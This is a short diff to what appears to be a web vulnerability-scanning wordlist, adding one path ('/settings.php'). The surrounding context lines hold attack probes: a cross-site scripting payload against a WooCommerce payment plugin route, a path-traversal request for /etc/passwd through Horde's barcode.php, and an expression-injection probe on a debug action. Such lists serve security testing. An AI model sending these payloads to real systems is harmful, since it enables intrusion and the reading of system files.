@@ -1026,3 +1026,4 @@
 /?rest_route=/woocommerce-gateway-nexi-xpay/googlepay/panonly/1&id=1</script><img%20src=x%20onerror=alert(document.domain)>
 /horde/util/barcode.php?type=../../../../../../../../../../../etc/./passwd%00
 /portal/displayAPSForm.action?debug=command&expression={{first}}*{{second}}
+/settings.php
